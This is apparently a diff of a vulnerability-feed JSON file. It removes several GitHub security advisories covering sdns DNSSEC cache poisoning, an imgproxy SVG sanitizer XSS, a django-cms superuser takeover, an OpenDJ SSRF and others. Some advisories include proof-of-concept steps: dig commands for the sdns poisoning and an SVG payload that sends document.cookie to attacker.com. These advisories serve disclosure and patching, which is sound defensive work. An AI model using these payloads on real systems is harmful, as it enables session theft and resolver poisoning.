-        "https://github.com/advisories/GHSA-6vhf-4wcm-2r83"
-      ],
-      "patchUrls": [
-        "https://github.com/zzet/gortex/commit/d79d6af909476b639f60fc9450c7713e818e2f76"
-      ],
-      "packages": [
-        {
-          "ecosystem": "go",
-          "name": "github.com/zzet/gortex",
-          "lt": "0.63.0",
-          "id": "CVE-2026-87003",
-          "ghsaId": "GHSA-6vhf-4wcm-2r83",
-          "cve": "CVE-2026-87003",
-          "cwe": "CWE-59",
-          "sev": "medium",
-          "note": "Gortex: Symlink Following in Indexer File-Walk Allows Out-of-Repo Content Disclosure via search_text"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0032
-    },
-    {
-      "id": "CVE-2026-85998",
-      "ghsaId": "GHSA-g5mh-6738-qgh9",
-      "cve": "CVE-2026-85998",
-      "cwe": "CWE-345",
-      "sev": "high",
-      "summary": "sdns: CD-bit query poisons shared cache - Bogus records served to validating (CD=0) clients",
-      "description": "### Summary\n\nA validating sdns instance (dnssec = \"on\") does not isolate the DNSSEC validation state of cached data across the CD (Checking Disabled) bit. A single query with CD=1 for a Bogus (validation-failing) name causes sdns to cache the unvalidated answer and then serve it as NOERROR to subsequent CD=0 queries — which, per DNSSEC, must receive SERVFAIL.\n\nThe effect is a DNSSEC downgrade / cache-poisoning primitive: on any resolver shared by more than one client, a client that sends CD=1 (or an attacker able to send queries to the resolver) can suppress DNSSEC validation for other clients who did not ask for it.\n\n### Affected version\n\n- Confirmed on sdns 1.7.2 (tested via the c1982/sdns:1.7.2 image).\n\n### PoC\n\nMinimal validating config sdns.conf:\n\n```\nbind = \":53\"\ndnssec = \"on\"\n# root trust anchors auto-bootstrap on first start\n```\n\nStart a fresh instance (cold cache):\n```\ndocker run --rm -d --name sdns \\\n-p 127.0.0.1:1053:53/udp -p 127.0.0.1:1053:53/tcp \\\n-v \"$PWD/sdns.conf:/sdns.conf:ro\" c1982/sdns:1.7.2\nsleep 6   # let trust anchors bootstrap\n```\n\nTest domain: dnssec-failed.org (Verisign's deliberately-Bogus DNSSEC test zone; brokendnssec.net reproduces identically).\n\nBaseline — cold cache, CD=0 (proves sdns validates):\n```\ndig @127.0.0.1 -p 1053 dnssec-failed.org A +noall +comment\n# → status: SERVFAIL      ✅ correctly rejects Bogus\n```\n\nPoisoning — fresh cold cache, CD=1 first, then CD=0:\n```\n# recreate the container to guarantee a cold cache, then:\ndig @127.0.0.1 -p 1053 dnssec-failed.org A +cd  +noall +comment   # attacker/opt-out query\n# → status: NOERROR       (expected: CD=1 suppresses SERVFAIL for THIS client)\n\ndig @127.0.0.1 -p 1053 dnssec-failed.org A       +noall +comment   # victim, validating\n# → status: NOERROR       ❌ BUG: must be SERVFAIL\n```\n\n## Expected vs actual\n\n| Query (same cold cache) | Expected | sdns 1.7.2 actual |\n|---|---|---|\n| CD=0, Bogus name | SERVFAIL | SERVFAIL ✅ |\n| CD=1, Bogus name (poison) | NOERROR (answer returned to this client) | NOERROR ✅ |\n| CD=0, Bogus name (victim, after CD=1) | **SERVFAIL** | **NOERROR** ❌ |\n\nThe victim's answer is served from cache (countdown TTL, no re-validation).\n\n## Comparison — Knot Resolver 6.4.0 (correct behavior)\n\nIdentical procedure, same test domains:\n\n| Query | Knot 6.4.0 |\n|---|---|\n| CD=1 (poison) | NOERROR (answer to the CD client) |\n| CD=0 (victim) | **SERVFAIL** ✅ |\n\n\nKnot validates regardless of CD, stores the Bogus verdict with the cache entry, returns the data only to ",
-      "publishedAt": "2026-12-11T17:58:38Z",
-      "updatedAt": "2026-12-11T17:58:40Z",
-      "url": "https://github.com/advisories/GHSA-g5mh-6738-qgh9",
-      "references": [
-        "https://github.com/semihalev/sdns/security/advisories/GHSA-g5mh-6738-qgh9",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-85998",
-        "https://github.com/semihalev/sdns/pull/505",
-        "https://github.com/semihalev/sdns/commit/4a639ea607340658897f3b40a4fdd37001c34f9d",
-        "https://github.com/semihalev/sdns/releases/tag/v1.7.3",
-        "https://github.com/advisories/GHSA-g5mh-6738-qgh9"
-      ],
-      "patchUrls": [
-        "https://github.com/semihalev/sdns/pull/505",
-        "https://github.com/semihalev/sdns/commit/4a639ea607340658897f3b40a4fdd37001c34f9d"
-      ],
-      "packages": [
-        {
-          "ecosystem": "go",
-          "name": "github.com/semihalev/sdns",
-          "lt": "1.7.3",
-          "id": "CVE-2026-85998",
-          "ghsaId": "GHSA-g5mh-6738-qgh9",
-          "cve": "CVE-2026-85998",
-          "cwe": "CWE-345",
-          "sev": "high",
-          "note": "sdns: CD-bit query poisons shared cache - Bogus records served to validating (CD=0) clients"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0032
     },
     {
       "id": "CVE-2026-59820",
@@ -42490,45 +42652,6 @@
       ],
       "kev": false,
       "epss": 0.0029
-    },
-    {
-      "id": "CVE-2026-115583",
-      "ghsaId": "GHSA-96f3-j94p-x9jv",
-      "cve": "CVE-2026-115583",
-      "cwe": "CWE-79",
-      "sev": "medium",
-      "summary": "imgproxy: SVG sanitizer bypass: javascript: href on anchor elements survives sanitization",
-      "description": "### Summary\nThere is a cross-site scripting (XSS) vulnerability in imgproxy's SVG sanitization logic. When `IMGPROXY_SANITIZE_SVG` is enabled, the sanitizer correctly strips dangerous tags and event handler attributes, but it fails to filter `javascript:` scheme URIs in `href` attributes on `<a>` elements. This means a malicious SVG containing a clickable link with a `javascript:` payload will pass through sanitization completely intact, and any downstream application that treats the output as safe HTML could expose its users to XSS.\n\n### Details\nThe problem is that the href-stripping logic in `svg.go` (lines 113–122) was written specifically to handle `<use>` elements — a known SVG attack vector — but the same dangerous pattern is possible on `<a>` elements too. When the server receives an SVG containing `<a href=\"javascript:...\">`, the sanitizer walks the element tree, checks whether the tag is a blocked element like `script` or `iframe`, strips any `on*` event handler attributes listed in `unsafe_attrs.go`, and then only removes the `href` if the current tag happens to be `use`. Because the code checks the tag name before deciding whether to strip `href`, an `<a>` element with a `javascript:` URI simply isn't covered. The malicious href survives sanitization unchanged and appears in the output as if it were legitimate. A direct imgproxy response does include a CSP sandbox header that provides some protection, but any downstream consumer that embeds or re-serves the sanitized SVG content without that header is fully exposed.\n\n### PoC\nThe following SVG demonstrates the issue — after passing through imgproxy with sanitization enabled, the `javascript:` href will be present and unmodified in the output, ready to execute when a user clicks the rendered element.\n\n```\n# Malicious SVG:\n# <svg xmlns=\"http://www.w3.org/2000/svg\"><a href=\"javascript:fetch('https://attacker.com/?c='+document.cookie)\"><rect width=\"200\" height=\"100\" fill=\"blue\"/><text y=\"50\">Click me</text></a></svg>\n# After imgproxy sanitization, the javascript: href is preserved in output\n```\n\n### Impact\nAny application that embeds imgproxy-sanitized SVGs and treats them as safe content could expose its users to XSS attacks. A user who clicks a visible element inside such an SVG (like a button or labeled shape) would trigger the attacker's JavaScript, potentially leaking session cookies or other sensitive data.\n\n### Fix\nExtend the href-filtering logic in `sanitizeElement` to apply to all elements, ",
-      "publishedAt": "2026-12-09T22:08:01Z",
-      "updatedAt": "2026-12-09T22:08:04Z",
-      "url": "https://github.com/advisories/GHSA-96f3-j94p-x9jv",
-      "references": [
-        "https://github.com/imgproxy/imgproxy/security/advisories/GHSA-96f3-j94p-x9jv",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-115583",
-        "https://github.com/imgproxy/imgproxy/pull/1702",
-        "https://github.com/imgproxy/imgproxy/commit/7196b819d7151f6575fe60c7ae49599baf4d1de1",
-        "https://github.com/imgproxy/imgproxy/releases/tag/v4.0.12",
-        "https://github.com/advisories/GHSA-96f3-j94p-x9jv"
-      ],
-      "patchUrls": [
-        "https://github.com/imgproxy/imgproxy/pull/1702",
-        "https://github.com/imgproxy/imgproxy/commit/7196b819d7151f6575fe60c7ae49599baf4d1de1"
-      ],
-      "packages": [
-        {
-          "ecosystem": "go",
-          "name": "github.com/imgproxy/imgproxy/v4",
-          "lt": "4.0.12",
-          "id": "CVE-2026-115583",
-          "ghsaId": "GHSA-96f3-j94p-x9jv",
-          "cve": "CVE-2026-115583",
-          "cwe": "CWE-79",
-          "sev": "medium",
-          "note": "imgproxy: SVG sanitizer bypass: javascript: href on anchor elements survives sanitization"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0028
     },
     {
       "id": "CVE-2026-144338",
@@ -51668,129 +51791,6 @@
           "cwe": "CWE-20",
           "sev": "high",
           "note": "convex-helpers stream and paginator cursors can bypass index range constraints"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "CVE-2026-97383",
-      "ghsaId": "GHSA-fph3-ppxq-vg3g",
-      "cve": "CVE-2026-97383",
-      "cwe": "CWE-532",
-      "sev": "medium",
-      "summary": "AbstractIntegratedModule: Exposed authentication Security Vulnerability in the P2P Layer",
-      "description": "### Vulnerabilities and Impacts\n- AbstractIntegratedModule has a Vulnerability in its P2P Layer using Socket based comms, The Vulnerability includes:\n\n- Vulnerability — auth token logged in plaintext in specific edge Cases during production (line 5929)\nCONFIRMED:\nprint(f'|| Authenticating agent: {agent_id} with token: {token}')\nlogger.info(f\"[==] Authenticating agent: {agent_id} with token: {token}\")\nBoth stdout AND log file contain the auth token in plaintext when the conditions matched during production, possible leftover of debugging process that only triggers in specific Scenarios, still worth noticing,\nAnyone with log access can extract valid tokens.\n\n- Patches\nThe Problem Has been Patched along with other related Vulnerabilities, the underlying patches are:\nFixed in 0.8.2:\n→ Empty allowed_ips in PRODUCTION/HARDENED mode now DENIES\nexternal IPs instead of allowing all\n→ Startup validation warns about dangerous config combinations\n→ Loopback (127.0.0.1) always permitted for local agent comms\n→ DEVELOPMENT/STAGING retains allow-all behavior with explicit warning\nsince local P2P testing requires it\n-> used json.loads encoded with utf-8 for better security.\nAll users who must use P2P For Deployment must use version 0.8.2+ To avoid the Stated vulnerabilities.\n\n- Workarounds\nAbstractIntegratedModule Already Has Robust SSL Based Authentication and Rate Limiting security to prevent this Vulnerabilities in older version, these Security features are already hardened.\n\n- Credits:\nDU Hongfei\nInstitute of Software, Chinese Academy of Sciences",
-      "publishedAt": "2026-12-11T22:19:03Z",
-      "updatedAt": "2026-12-11T22:19:06Z",
-      "url": "https://github.com/advisories/GHSA-fph3-ppxq-vg3g",
-      "references": [
-        "https://github.com/Micro-Novelty/IntegratedPipeline-Framework-for-Continual-learning-Machine-Learning-Models/security/advisories/GHSA-fph3-ppxq-vg3g",
-        "https://github.com/Micro-Novelty/IntegratedPipeline-Framework-for-Continual-learning-Machine-Learning-Models/commit/21501da815a782d18383b2746fffc1115a367e50",
-        "https://github.com/Micro-Novelty/abstract-modules/releases/tag/v0.8.2",
-        "https://github.com/advisories/GHSA-fph3-ppxq-vg3g"
-      ],
-      "patchUrls": [
-        "https://github.com/Micro-Novelty/IntegratedPipeline-Framework-for-Continual-learning-Machine-Learning-Models/commit/21501da815a782d18383b2746fffc1115a367e50"
-      ],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "AbstractIntegratedModule",
-          "ge": "0.1.0",
-          "lt": "0.8.2",
-          "id": "CVE-2026-97383",
-          "ghsaId": "GHSA-fph3-ppxq-vg3g",
-          "cve": "CVE-2026-97383",
-          "cwe": "CWE-532",
-          "sev": "medium",
-          "note": "AbstractIntegratedModule: Exposed authentication Security Vulnerability in the P2P Layer"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "CVE-2026-149038",
-      "ghsaId": "GHSA-vwcw-r26r-22cc",
-      "cve": "CVE-2026-149038",
-      "cwe": "CWE-269",
-      "sev": "high",
-      "summary": "Delegated django CMS administrators can take over superuser accounts",
-      "description": "## Summary\n\nWhen the CMS permission system is enabled (`CMS_PERMISSION = True`), a staff user who has been delegated user management rights can change the password of a **superuser** account through the \"Users (page)\" admin, and then log in as that superuser. This converts a scoped, delegated administrator into a full site administrator.\n\n## Details\n\ndjango-cms builds a delegation hierarchy on top of Django's admin. `PageUserAdmin` restricts what a delegated administrator may see and do to the set of *subordinate* users returned by `cms.utils.permissions.get_subordinate_users()`.\n\nThat function had no notion of superusers being off-limits. At the top of the hierarchy it returned every user in the system:\n\n```python\n# cms/utils/permissions.py (before the fix)\nif user_level == ROOT_USER_LEVEL:\n    return get_user_model().objects.all()   # includes superusers\n```\n\n`ROOT_USER_LEVEL` is reached by any user holding a `GlobalPagePermission` with `can_change_permissions=True` — not just superusers (`get_user_permission_level()`, `cms/utils/permissions.py`).\n\n`PageUserAdmin.get_queryset()` filters on that set, so superuser `PageUser` records appeared in the changelist and were resolvable by `get_object()`.\n\n`PageUserAdmin` did guard the *edit form*: `get_readonly_fields()` adds `is_superuser` to the read-only fields for non-superusers, so a delegated administrator could not grant themselves the superuser flag. But Django's `UserAdmin.user_change_password()` is a separate endpoint (`<id>/password/`) whose only authorisation check is `has_change_permission(request, user)` — which returned `True`, because the superuser was considered a subordinate. The read-only field guard does not apply there.\n\nThe two protections were therefore inconsistent: the flag could not be granted, but the account holding it could simply be taken over.\n\nNote the deeper issue is not limited to the password endpoint. Because superusers were in the subordinate queryset, a delegated administrator could also open the superuser's change form and alter its username or email address, opening a second route to takeover via the password reset flow.\n\n### Preconditions\n\nAll of the following must hold:\n\n1. `CMS_PERMISSION = True`.\n2. The attacker is an authenticated staff user holding the `cms.change_pageuser` model    permission **and** `GlobalPagePermission(can_change_permissions=True)` (or an    equivalent `PagePermission` at a level above the target).\n3. The victim superuser exists as a `PageUser` ro",
-      "publishedAt": "2026-12-09T00:46:30Z",
-      "updatedAt": "2026-12-11T21:22:04Z",
-      "url": "https://github.com/advisories/GHSA-vwcw-r26r-22cc",
-      "references": [
-        "https://github.com/django-cms/django-cms/security/advisories/GHSA-vwcw-r26r-22cc",
-        "https://github.com/django-cms/django-cms/commit/be0baa565572d82ca1290b22bb3ad5eb8129a347",
-        "https://github.com/django-cms/django-cms/releases/tag/5.0.10",
-        "https://github.com/django-cms/django-cms/releases/tag/5.1.1",
-        "https://github.com/advisories/GHSA-vwcw-r26r-22cc"
-      ],
-      "patchUrls": [
-        "https://github.com/django-cms/django-cms/commit/be0baa565572d82ca1290b22bb3ad5eb8129a347"
-      ],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "django-cms",
-          "ge": "3.0",
-          "lt": "5.0.10",
-          "id": "CVE-2026-149038",
-          "ghsaId": "GHSA-vwcw-r26r-22cc",
-          "cve": "CVE-2026-149038",
-          "cwe": "CWE-269",
-          "sev": "high",
-          "note": "Delegated django CMS administrators can take over superuser accounts"
-        },
-        {
-          "ecosystem": "pip",
-          "name": "django-cms",
-          "ge": "5.1.0",
-          "lt": "5.1.1",
-          "id": "CVE-2026-149038",
-          "ghsaId": "GHSA-vwcw-r26r-22cc",
-          "cve": "CVE-2026-149038",
-          "cwe": "CWE-269",
-          "sev": "high",
-          "note": "Delegated django CMS administrators can take over superuser accounts"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "CVE-2026-77279",
-      "ghsaId": "GHSA-68r5-9hpg-7qw9",
-      "cve": "CVE-2026-77279",
-      "cwe": "CWE-73",
-      "sev": "critical",
-      "summary": "OpenDJ unauthenticated SSRF, local file read and unbounded-read DoS in the DSMLv2 gateway",
-      "description": "The DSMLv2 SOAP gateway (opendj-dsml-servlet) in OpenIdentityPlatform OpenDJ through 5.1.1 dereferences attacker-supplied xsd:anyURI values server-side without a scheme allowlist, egress filtering, or a size cap, and is reachable without authentication by default. A remote unauthenticated attacker can submit a DSML add/modify request whose value is a URI to (1) perform server-side request forgery against internal services and the cloud metadata endpoint (SSRF), (2) read local files via file: URIs, and (3) exhaust memory through an unbounded response read (DoS). Fixed in 5.1.2: anyURI dereferencing is disabled by default; when enabled it is limited to an http/https allowlist, rejects loopback/link-local/private/reserved targets, refuses HTTP redirects, and caps the bytes read. The gateway also now requires container-managed authentication by default.",
-      "publishedAt": "2026-07-24T21:46:06Z",
-      "updatedAt": "2026-12-11T21:06:03Z",
-      "url": "https://github.com/advisories/GHSA-68r5-9hpg-7qw9",
-      "references": [
-        "https://github.com/OpenIdentityPlatform/OpenDJ/security/advisories/GHSA-68r5-9hpg-7qw9",
-        "https://github.com/OpenIdentityPlatform/OpenDJ/commit/131e8576dcf3613f944c3e02527959bbf52370c3",
-        "https://github.com/OpenIdentityPlatform/OpenDJ/releases/tag/5.1.2",
-        "https://github.com/advisories/GHSA-68r5-9hpg-7qw9"
-      ],
-      "patchUrls": [
-        "https://github.com/OpenIdentityPlatform/OpenDJ/commit/131e8576dcf3613f944c3e02527959bbf52370c3"
-      ],
-      "packages": [
-        {
-          "ecosystem": "maven",
-          "name": "org.openidentityplatform.opendj:opendj-dsml-servlet",
-          "lt": "5.1.2",
-          "id": "CVE-2026-77279",
-          "ghsaId": "GHSA-68r5-9hpg-7qw9",
-          "cve": "CVE-2026-77279",
-          "cwe": "CWE-73",
-          "sev": "critical",
-          "note": "OpenDJ unauthenticated SSRF, local file read and unbounded-read DoS in the DSMLv2 gateway"
         }
       ],
       "kev": false,
